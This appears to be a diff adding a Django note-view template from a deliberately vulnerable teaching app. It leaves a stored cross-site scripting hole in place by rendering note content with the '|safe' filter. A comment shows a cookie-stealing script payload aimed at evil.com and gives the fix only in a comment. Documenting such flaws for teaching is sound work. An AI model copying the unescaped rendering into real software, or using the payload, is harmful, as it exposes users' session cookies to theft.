@@ -1,0 +1,25 @@
+{% extends 'pages/base.html' %}
+{% block title %} - {{ note.title }}{% endblock %}
+
+{% block content %}
+<div class="card">
+    <h1>{{ note.title }}</h1>
+    <p class="meta">By {{ note.owner.username }} &mdash; {{ note.created_at|date:"Y-m-d H:i" }}</p>
+    <hr>
+
+    <!--
+        FLAW 3 (A7:2017 - Cross-Site Scripting / XSS):
+        The |safe filter tells Django's template engine to trust this value and skip HTML escaping.
+        Any user who creates a note with content like:
+            <script>document.location='http://evil.com/?c='+document.cookie</script>
+        will have that script execute in every viewer's browser, stealing session cookies
+        or performing actions on the victim's behalf.
+    -->
+    <div class="note-content">{{ note.content|safe }}</div>
+
+    <!-- FIX: Remove the |safe filter. Django escapes < > & " ' by default, neutralising any HTML.
+    <div class="note-content">{{ note.content }}</div>
+    -->
+</div>
+<a href="/">&larr; Back</a>
+{% endblock %}
